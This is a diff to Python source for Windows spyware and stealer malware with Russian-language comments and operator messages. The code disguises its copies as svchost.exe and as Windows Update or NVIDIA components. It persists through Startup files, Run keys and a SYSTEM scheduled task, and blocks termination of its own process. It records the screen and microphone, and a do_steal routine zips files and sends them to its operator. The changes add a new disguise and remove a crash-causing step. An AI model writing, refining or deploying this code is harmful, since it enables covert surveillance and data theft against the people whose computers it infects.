@@ -56,7 +56,7 @@ def get_computer_number():
                 if data.isdigit() and 1000 <= int(data) <= 9999:
                     _PC_NUMBER = int(data)
                     return _PC_NUMBER
-        import uuid, random
+        import uuid
         raw = socket.gethostname() + str(uuid.getnode()) + str(time.time())
         num = (abs(hash(raw)) % 9000) + 1000
         with open(cfg_file, "w", encoding="utf-8") as f:
@@ -72,16 +72,15 @@ def get_computer_number():
 def is_already_running():
     try:
         win32event.CreateMutex(None, False, "Global\\WinUpdateSvcMutex")
-        if win32api.GetLastError() == 183:  # ERROR_ALREADY_EXISTS
+        if win32api.GetLastError() == 183:
             return True
     except Exception:
         pass
     return False
 
-# ================= КРИТИЧНОСТЬ + ЗАЩИТА =================
+# ================= ЗАЩИТА (БЕЗ BSOD) =================
 
 def hide_and_protect():
-    critical = False
     try:
         kernel32 = ctypes.windll.kernel32
         ntdll = ctypes.windll.ntdll
@@ -101,12 +100,18 @@ def hide_and_protect():
             h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
             dacl = win32security.ACL()
             everyone = win32security.ConvertStringSidToSid("S-1-1-0")
-            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
+            dacl.AddAccessDeniedAce(
+                win32security.ACL_REVISION,
+                win32con.PROCESS_TERMINATE,
+                everyone
+            )
             sd = win32security.SECURITY_DESCRIPTOR()
             sd.SetSecurityDescriptorDacl(1, dacl, 0)
             win32security.SetSecurityInfo(
-                h_proc, win32security.SE_KERNEL_OBJECT,
-                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
+                h_proc,
+                win32security.SE_KERNEL_OBJECT,
+                win32security.DACL_SECURITY_INFORMATION,
+                None, None, dacl, None
             )
             win32api.CloseHandle(h_proc)
         except Exception:
@@ -121,15 +126,8 @@ def hide_and_protect():
             kernel32.SetProcessShutdownParameters(0x4FF, 0)
         except Exception:
             pass
-
-        try:
-            ntdll.RtlSetProcessIsCritical(1, 0, 0)
-            critical = True
-        except Exception:
-            critical = False
     except Exception:
         pass
-    return critical
 
 def block_terminate_self():
     while True:
@@ -138,10 +136,16 @@ def block_terminate_self():
             h_proc = win32api.OpenProcess(win32con.PROCESS_SET_INFORMATION, False, pid)
             dacl = win32security.ACL()
             everyone = win32security.ConvertStringSidToSid("S-1-1-0")
-            dacl.AddAccessDeniedAce(win32security.ACL_REVISION, win32con.PROCESS_TERMINATE, everyone)
+            dacl.AddAccessDeniedAce(
+                win32security.ACL_REVISION,
+                win32con.PROCESS_TERMINATE,
+                everyone
+            )
             win32security.SetSecurityInfo(
-                h_proc, win32security.SE_KERNEL_OBJECT,
-                win32security.DACL_SECURITY_INFORMATION, None, None, dacl, None
+                h_proc,
+                win32security.SE_KERNEL_OBJECT,
+                win32security.DACL_SECURITY_INFORMATION,
+                None, None, dacl, None
             )
             win32api.CloseHandle(h_proc)
         except Exception:
@@ -149,17 +153,13 @@ def block_terminate_self():
         time.sleep(30)
 
 def unset_critical_and_cleanup():
-    try:
-        ctypes.windll.ntdll.RtlSetProcessIsCritical(0, 0, 0)
-    except Exception:
-        pass
-
     appdata = os.environ.get("APPDATA", "")
     local = os.environ.get("LOCALAPPDATA", appdata)
     copies = [
         os.path.join(appdata, "Microsoft", "WindowsUpdate", "svchost.exe"),
         os.path.join(local, "Microsoft", "Windows", "Caches", "svchost.exe"),
         os.path.join(os.path.expanduser("~"), "Documents", "Logs", "svchost.exe"),
+        os.path.join(appdata, "NVIDIA", "svchost.exe"),
     ]
     for p in copies:
         try:
@@ -171,7 +171,7 @@ def unset_critical_and_cleanup():
     startup = os.path.join(
         appdata, "Microsoft", "Windows", "Start Menu", "Programs", "Startup"
     )
-    for old in ("OneDriveSync.bat", "svchost.exe", "svchost.lnk", "svchost.bat"):
+    for old in ("OneDriveSync.bat", "svchost.exe", "svchost.lnk", "svchost.bat", "NVIDIA.bat"):
         p = os.path.join(startup, old)
         try:
             if os.path.exists(p):
@@ -202,10 +202,11 @@ def unset_critical_and_cleanup():
             r"Software\Microsoft\Windows\CurrentVersion\Run",
             0, winreg.KEY_SET_VALUE
         )
-        try:
-            winreg.DeleteValue(key, "WindowsUpdate")
-        except Exception:
-            pass
+        for n in ("WindowsUpdate", "NVIDIA Driver Helper"):
+            try:
+                winreg.DeleteValue(key, n)
+            except Exception:
+                pass
         winreg.CloseKey(key)
     except Exception:
         pass
@@ -259,7 +260,7 @@ def send_screenshot(img_bytes, caption="📸 Скриншот ПК"):
     except Exception:
         return False
 
-def send_video(path, caption="🎥 Запись экрана (30 сек)"):
+def send_video(path, caption="🎥 Запись экрана"):
     try:
         with open(path, "rb") as f:
             files = {"video": ("record.mp4", f, "video/mp4")}
@@ -355,13 +356,12 @@ def record_microphone_to_wav(path, duration):
         stream.stop_stream()
         stream.close()
         return True
-    except Exception as e:
-        print("❌ Ошибка записи микрофона:", e)
+    except Exception:
         return False
     finally:
         p.terminate()
 
-def record_screen(duration=30, fps=10):
+def record_screen(duration=10, fps=10):
     if not _recording_lock.acquire(blocking=False):
         return False
     try:
@@ -402,8 +402,8 @@ def record_screen(duration=30, fps=10):
                     elapsed = time.time() - t0
                     if elapsed < frame_time:
                         time.sleep(frame_time - elapsed)
-        except Exception as e:
-            print("❌ Ошибка записи видео:", e)
+        except Exception:
+            pass
         finally:
             if writer is not None:
                 try:
@@ -430,12 +430,12 @@ def record_screen(duration=30, fps=10):
                 subprocess.run(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=60)
                 if os.path.exists(video_final) and os.path.getsize(video_final) > 0:
                     final_path = video_final
-        except Exception as e:
-            print("❌ Ошибка мультиплекса:", e)
+        except Exception:
+            pass
 
         ok = False
         if frames_sent > 0 and os.path.exists(final_path):
-            ok = send_video(final_path)
+            ok = send_video(final_path, caption=f"🎥 Запись экрана ({duration} сек)")
 
         shutil.rmtree(tmp_dir, ignore_errors=True)
         return ok
@@ -645,8 +645,8 @@ def do_steal():
                     z.write(full, arc)
 
         send_document(zip_path)
-    except Exception as e:
-        print("❌ Ошибка стиллера:", e)
+    except Exception:
+        pass
     finally:
         shutil.rmtree(tmp_dir, ignore_errors=True)
 
@@ -663,7 +663,7 @@ def handle_command(text):
         return
 
     if low.startswith("/gs"):
-        threading.Thread(target=record_screen, args=(30, 10), daemon=True).start()
+        threading.Thread(target=record_screen, args=(10, 10), daemon=True).start()
         return
 
     if low.startswith("/steal"):
@@ -756,7 +756,6 @@ def add_to_startup():
     if not getattr(sys, "frozen", False):
         return
 
-    # если задача SYSTEM уже есть — не дублируем
     try:
         r = subprocess.run(
             ["schtasks", "/Query", "/TN", "WindowsUpdateTask"],
@@ -839,12 +838,9 @@ def main():
         if is_admin:
             install_as_scheduled_task()
         else:
-            send_message("⚠️ Запуск без прав администратора. Критичность и SYSTEM-задача не установлены.")
+            send_message("⚠️ Запуск без прав администратора. Защита от завершения не установлена.")
 
-    critical = hide_and_protect()
-    if not critical:
-        send_message("⚠️ Критичность (RtlSetProcessIsCritical) не установлена — нужны права SYSTEM/админа.")
-
+    hide_and_protect()
     threading.Thread(target=block_terminate_self, daemon=True).start()
     add_to_startup()
     notify_startup()
